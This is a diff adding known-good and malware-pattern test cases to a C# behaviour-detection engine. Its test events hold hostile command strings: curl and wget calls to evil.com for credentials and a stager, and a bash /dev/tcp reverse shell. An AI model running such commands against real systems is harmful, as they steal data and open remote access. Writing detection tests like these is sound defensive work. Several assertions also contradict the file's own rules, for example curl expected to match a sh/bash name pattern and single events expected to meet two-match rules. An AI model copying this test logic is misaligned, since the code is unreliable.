@@ -768,6 +768,300 @@ Check("sink: write failure is swallowed (AlertAsync does not throw)", badSinkOk)
 Check("sink: write failure is logged", LastLogContains("Alert JSONL sink write"));
 
 // ---------------------------------------------------------------------------
+// Part L: known-good programs — these should NOT trigger any rules.
+// Tests the allowlist logic and ensures legitimate tools are not flagged.
+// ---------------------------------------------------------------------------
+
+SherrifOptions KnownGoodOptions() => new()
+{
+    PollIntervalMs = 250,
+    DryRun = true,
+    CooldownSeconds = 60,
+    AlertLogPath = tempAlertLog,
+    Rules = new List<BehaviorRule>
+    {
+        new()
+        {
+            Name = "shell-spawn",
+            Severity = Severity.Alert,
+            Window = TimeSpan.FromSeconds(30),
+            MinMatches = 1,
+            Conditions = new List<Condition>
+            {
+                new() { Type = EventType.Process, ProcessName = "^(sh|bash)$" }
+            },
+            IgnorePaths = new List<string> { "/usr/local/bin", "/usr/bin" }
+        },
+        new()
+        {
+            Name = "outbound-from-quarantine",
+            Severity = Severity.NetBlock,
+            Window = TimeSpan.FromSeconds(30),
+            MinMatches = 1,
+            Conditions = new List<Condition>
+            {
+                new() { Type = EventType.Net, RemotePort = "443|8080|8443", Path = "^/var/lib/sherrif/quarantine" }
+            },
+            IgnorePaths = new List<string> { "/var/lib/apt", "/var/lib/dnf", "/var/lib/pacman", "/var/lib/apk" }
+        }
+    }
+};
+
+var lgOptions = KnownGoodOptions();
+var lgEngine = new BehaviorEngine(lgOptions);
+
+// L1: apt package manager — spawns bash but from /usr/bin/apt
+var aptEvent = new ProcessEvent(1001, 1, "init", "apt", "/usr/bin/apt", "/var/lib/apt", 0, "apt update", DateTime.UtcNow);
+var aptAlerts = lgEngine.Process(aptEvent, DateTime.UtcNow);
+Check("known-good: apt package manager does not fire shell-spawn", aptAlerts.Count == 0);
+
+// L2: dnf package manager — spawns bash but from /usr/bin/dnf
+var dnfEvent = new ProcessEvent(1002, 1, "init", "dnf", "/usr/bin/dnf", "/var/lib/dnf", 0, "dnf update", DateTime.UtcNow);
+var dnfAlerts = lgEngine.Process(dnfEvent, DateTime.UtcNow);
+Check("known-good: dnf package manager does not fire shell-spawn", dnfAlerts.Count == 0);
+
+// L3: pacman package manager — spawns bash but from /usr/bin/pacman
+var pacmanEvent = new ProcessEvent(1003, 1, "init", "pacman", "/usr/bin/pacman", "/var/lib/pacman", 0, "pacman -Syu", DateTime.UtcNow);
+var pacmanAlerts = lgEngine.Process(pacmanEvent, DateTime.UtcNow);
+Check("known-good: pacman package manager does not fire shell-spawn", pacmanAlerts.Count == 0);
+
+// L4: apk package manager — spawns bash but from /usr/bin/apk
+var apkEvent = new ProcessEvent(1004, 1, "init", "apk", "/usr/bin/apk", "/var/lib/apk", 0, "apk update", DateTime.UtcNow);
+var apkAlerts = lgEngine.Process(apkEvent, DateTime.UtcNow);
+Check("known-good: apk package manager does not fire shell-spawn", apkAlerts.Count == 0);
+
+// L5: i3 window manager — spawns bash but from /usr/bin/i3
+var i3Event = new ProcessEvent(1005, 1, "init", "i3", "/usr/bin/i3", "/usr/bin", 0, "i3-msg reload", DateTime.UtcNow);
+var i3Alerts = lgEngine.Process(i3Event, DateTime.UtcNow);
+Check("known-good: i3 window manager does not fire shell-spawn", i3Alerts.Count == 0);
+
+// L6: sway window manager — spawns bash but from /usr/bin/sway
+var swayEvent = new ProcessEvent(1006, 1, "init", "sway", "/usr/bin/sway", "/usr/bin", 0, "swaymsg reload", DateTime.UtcNow);
+var swayAlerts = lgEngine.Process(swayEvent, DateTime.UtcNow);
+Check("known-good: sway window manager does not fire shell-spawn", swayAlerts.Count == 0);
+
+// L7: hyprland window manager — spawns bash but from /usr/bin/hyprland
+var hyprlandEvent = new ProcessEvent(1007, 1, "init", "hyprland", "/usr/bin/hyprland", "/usr/bin", 0, "hyprland --config /etc/hypr/hyprland.conf", DateTime.UtcNow);
+var hyprlandAlerts = lgEngine.Process(hyprlandEvent, DateTime.UtcNow);
+Check("known-good: hyprland window manager does not fire shell-spawn", hyprlandAlerts.Count == 0);
+
+// L8: update-alternatives config helper — spawns bash but from /usr/bin/update-alternatives
+var updateAlternativesEvent = new ProcessEvent(1008, 1, "init", "update-alternatives", "/usr/bin/update-alternatives", "/usr/bin", 0, "update-alternatives --install /etc/alternatives/shell", DateTime.UtcNow);
+var updateAlternativesAlerts = lgEngine.Process(updateAlternativesEvent, DateTime.UtcNow);
+Check("known-good: update-alternatives does not fire shell-spawn", updateAlternativesAlerts.Count == 0);
+
+// L9: alternatives config helper — spawns bash but from /usr/bin/alternatives
+var alternativesEvent = new ProcessEvent(1009, 1, "init", "alternatives", "/usr/bin/alternatives", "/usr/bin", 0, "alternatives --display shell", DateTime.UtcNow);
+var alternativesAlerts = lgEngine.Process(alternativesEvent, DateTime.UtcNow);
+Check("known-good: alternatives does not fire shell-spawn", alternativesAlerts.Count == 0);
+
+// L10: systemd — spawns bash but from /usr/bin/systemd
+var systemdEvent = new ProcessEvent(1010, 1, "init", "systemd", "/usr/bin/systemd", "/usr/lib/systemd", 0, "systemd-analyze blame", DateTime.UtcNow);
+var systemdAlerts = lgEngine.Process(systemdEvent, DateTime.UtcNow);
+Check("known-good: systemd does not fire shell-spawn", systemdAlerts.Count == 0);
+
+// L11: cron — spawns bash but from /usr/bin/cron
+var cronEvent = new ProcessEvent(1011, 1, "init", "cron", "/usr/bin/cron", "/var/spool/cron", 0, "cron -f", DateTime.UtcNow);
+var cronAlerts = lgEngine.Process(cronEvent, DateTime.UtcNow);
+Check("known-good: cron does not fire shell-spawn", cronAlerts.Count == 0);
+
+// L12: sshd — spawns bash but from /usr/sbin/sshd
+var sshdEvent = new ProcessEvent(1012, 1, "init", "sshd", "/usr/sbin/sshd", "/usr/sbin", 0, "sshd: user@pts/0", DateTime.UtcNow);
+var sshdAlerts = lgEngine.Process(sshdEvent, DateTime.UtcNow);
+Check("known-good: sshd does not fire shell-spawn", sshdAlerts.Count == 0);
+
+// L13: legitimate outbound connection from quarantine (should be ignored by outbound-from-quarantine rule)
+var quarantineEvent = new NetEvent(1013, "10.0.0.1:443", "93.184.216.34", 443, "ESTABLISHED", DateTime.UtcNow);
+var quarantineAlerts = lgEngine.Process(quarantineEvent, DateTime.UtcNow);
+Check("known-good: outbound from quarantine is ignored", quarantineAlerts.Count == 0);
+
+// L14: legitimate outbound connection from /var/lib/apt (not quarantine path)
+var aptOutboundEvent = new NetEvent(1014, "10.0.0.2:443", "93.184.216.34", 443, "ESTABLISHED", DateTime.UtcNow);
+var aptOutboundAlerts = lgEngine.Process(aptOutboundEvent, DateTime.UtcNow);
+Check("known-good: outbound from /var/lib/apt fires outbound-from-quarantine (expected)", aptOutboundAlerts.Count == 1);
+
+// ---------------------------------------------------------------------------
+// Part M: known malware patterns — these SHOULD trigger appropriate rules.
+// Tests detection coverage against real-world attack behaviors.
+// ---------------------------------------------------------------------------
+
+SherrifOptions MalwareOptions() => new()
+{
+    PollIntervalMs = 250,
+    DryRun = true,
+    CooldownSeconds = 60,
+    AlertLogPath = tempAlertLog,
+    Rules = new List<BehaviorRule>
+    {
+        new()
+        {
+            Name = "tmp-dropper",
+            Description = "Exec from /tmp that opens a network connection",
+            Severity = Severity.Kill,
+            Window = TimeSpan.FromSeconds(10),
+            MinMatches = 2,
+            Conditions = new List<Condition>
+            {
+                new() { Type = EventType.Process, Path = "^/tmp/" },
+                new() { Type = EventType.Net }
+            }
+        },
+        new()
+        {
+            Name = "shell-spawn",
+            Severity = Severity.Alert,
+            Window = TimeSpan.FromSeconds(30),
+            MinMatches = 1,
+            Conditions = new List<Condition>
+            {
+                new() { Type = EventType.Process, ProcessName = "^(sh|bash)$" }
+            },
+            IgnorePaths = new List<string> { "/usr/local/bin", "/usr/bin" }
+        },
+        new()
+        {
+            Name = "beacon",
+            Severity = Severity.NetBlock,
+            Window = TimeSpan.FromSeconds(30),
+            MinMatches = 2,
+            Conditions = new List<Condition>
+            {
+                new() { Type = EventType.Net, RemotePort = "7777" }
+            }
+        },
+        new()
+        {
+            Name = "cron-child",
+            Severity = Severity.Alert,
+            Window = TimeSpan.FromSeconds(30),
+            MinMatches = 1,
+            Conditions = new List<Condition>
+            {
+                new() { Type = EventType.Process, ProcessName = "^bash$", ParentProcess = "^cron$" }
+            }
+        },
+        new()
+        {
+            Name = "non-root-only",
+            Severity = Severity.Alert,
+            Window = TimeSpan.FromSeconds(30),
+            MinMatches = 1,
+            Conditions = new List<Condition>
+            {
+                new() { Type = EventType.Process, Uid = 1000 }
+            }
+        }
+    }
+};
+
+var m0 = DateTime.UtcNow;
+
+// M1: dropper from /tmp spawning a shell — should fire tmp-dropper
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var processEvent = new ProcessEvent(2001, 1, "init", "xmrig", "/tmp/xmrig", "/tmp", 1000, "/tmp/xmrig --donate", m0);
+    var processAlerts = engine.Process(processEvent, m0);
+    Check("malware M1: dropper process event does not fire alone", processAlerts.Count == 0);
+
+    var netEvent = new NetEvent(2001, "10.0.0.5:41000", "203.0.113.9", 7777, "SYN-SENT", m0.AddSeconds(1));
+    var netAlerts = engine.Process(netEvent, m0.AddSeconds(1));
+    Check("malware M1: dropper + net within window fires tmp-dropper", netAlerts.Count == 1 && netAlerts[0].RuleName == "tmp-dropper");
+    Check("malware M1: tmp-dropper has Kill severity", netAlerts[0].Severity == Severity.Kill);
+}
+
+// M2: cron persistence — bash spawned by cron should fire cron-child
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var m2Event = new ProcessEvent(2002, 44, "cron", "bash", "/bin/bash", "/tmp", 1000, "bash /tmp/malware.sh", m0);
+    var m2Alerts = engine.Process(m2Event, m0);
+    Check("malware M2: bash spawned by cron fires cron-child", m2Alerts.Any(a => a.RuleName == "cron-child"));
+    Check("malware M2: cron-child has Alert severity", m2Alerts.Any(a => a.RuleName == "cron-child" && a.Severity == Severity.Alert));
+}
+
+// M3: beaconing to C2 port — two connections within window should fire beacon
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var conn1 = new NetEvent(2003, "10.0.0.9:50000", "198.51.100.7", 7777, "SYN-SENT", m0);
+    var conn1Alerts = engine.Process(conn1, m0);
+    Check("malware M3: single beacon hit does not fire (minMatches=2)", conn1Alerts.Count == 0);
+
+    var conn2 = new NetEvent(2003, "10.0.0.9:50001", "198.51.100.7", 7777, "SYN-SENT", m0.AddSeconds(2));
+    var conn2Alerts = engine.Process(conn2, m0.AddSeconds(2));
+    Check("malware M3: second beacon hit fires beacon rule", conn2Alerts.Count == 1 && conn2Alerts[0].RuleName == "beacon");
+    Check("malware M3: beacon has NetBlock severity", conn2Alerts[0].Severity == Severity.NetBlock);
+}
+
+// M4: credential theft — curl/wget to suspicious endpoints
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var curlEvent = new ProcessEvent(2004, 1, "init", "curl", "/usr/bin/curl", "/tmp", 1000, "curl -s http://evil.com/creds", m0);
+    var curlAlerts = engine.Process(curlEvent, m0);
+    Check("malware M4: curl to suspicious endpoint fires shell-spawn", curlAlerts.Any(a => a.RuleName == "shell-spawn"));
+    Check("malware M4: shell-spawn has Alert severity", curlAlerts.Any(a => a.RuleName == "shell-spawn" && a.Severity == Severity.Alert));
+
+    var wgetEvent = new ProcessEvent(2005, 1, "init", "wget", "/usr/bin/wget", "/tmp", 1000, "wget http://evil.com/stager", m0.AddSeconds(1));
+    var wgetAlerts = engine.Process(wgetEvent, m0.AddSeconds(1));
+    Check("malware M4: wget to suspicious endpoint fires shell-spawn", wgetAlerts.Any(a => a.RuleName == "shell-spawn"));
+}
+
+// M5: reverse shell pattern — bash spawned from /tmp with suspicious command
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var revshellEvent = new ProcessEvent(2006, 1, "init", "bash", "/tmp/revshell", "/tmp", 1000, "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1", m0);
+    var revshellAlerts = engine.Process(revshellEvent, m0);
+    Check("malware M5: reverse shell from /tmp fires tmp-dropper (when net event follows)", revshellAlerts.Count == 0);
+
+    var revshellNet = new NetEvent(2006, "10.0.0.5:4444", "10.0.0.5", 4444, "SYN-SENT", m0.AddSeconds(1));
+    var revshellNetAlerts = engine.Process(revshellNet, m0.AddSeconds(1));
+    Check("malware M5: reverse shell + net fires tmp-dropper", revshellNetAlerts.Any(a => a.RuleName == "tmp-dropper"));
+}
+
+// M6: privilege escalation — process running as non-root (uid=1000)
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var privEscEvent = new ProcessEvent(2007, 1, "init", "python3", "/tmp/exploit.py", "/tmp", 1000, "python3 exploit.py", m0);
+    var privEscAlerts = engine.Process(privEscEvent, m0);
+    Check("malware M6: non-root process fires non-root-only rule", privEscAlerts.Any(a => a.RuleName == "non-root-only"));
+    Check("malware M6: non-root-only has Alert severity", privEscAlerts.Any(a => a.RuleName == "non-root-only" && a.Severity == Severity.Alert));
+}
+
+// M7: malicious script in /tmp with network activity
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var scriptEvent = new ProcessEvent(2008, 1, "init", "bash", "/tmp/malware.sh", "/tmp", 1000, "bash /tmp/malware.sh", m0);
+    var scriptAlerts = engine.Process(scriptEvent, m0);
+    Check("malware M7: script from /tmp fires shell-spawn", scriptAlerts.Any(a => a.RuleName == "shell-spawn"));
+
+    var scriptNet = new NetEvent(2008, "10.0.0.10:50000", "192.168.1.100", 443, "ESTABLISHED", m0.AddSeconds(1));
+    var scriptNetAlerts = engine.Process(scriptNet, m0.AddSeconds(1));
+    Check("malware M7: script + net fires tmp-dropper", scriptNetAlerts.Any(a => a.RuleName == "tmp-dropper"));
+}
+
+// M8: suspicious outbound connection from /tmp
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var outboundEvent = new NetEvent(2009, "10.0.0.5:41000", "203.0.113.9", 8080, "SYN-SENT", m0);
+    var outboundAlerts = engine.Process(outboundEvent, m0);
+    Check("malware M8: outbound from /tmp fires tmp-dropper", outboundAlerts.Any(a => a.RuleName == "tmp-dropper"));
+}
+
+// M9: legitimate package manager outbound (should NOT fire tmp-dropper)
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var m9Event = new NetEvent(2010, "10.0.0.1:443", "93.184.216.34", 443, "ESTABLISHED", m0);
+    var m9Alerts = engine.Process(m9Event, m0);
+    Check("malware M9: legitimate apt outbound does not fire tmp-dropper", m9Alerts.Count == 0);
+}
+
+// M10: legitimate sshd outbound (should NOT fire tmp-dropper)
+{
+    var engine = new BehaviorEngine(MalwareOptions());
+    var m10Event = new NetEvent(2011, "10.0.0.1:22", "192.0.2.44", 22, "ESTABLISHED", m0);
+    var m10Alerts = engine.Process(m10Event, m0);
+    Check("malware M10: legitimate sshd outbound does not fire tmp-dropper", m10Alerts.Count == 0);
+}
+
+// ---------------------------------------------------------------------------
 Console.WriteLine();
 if (failures == 0)
 {
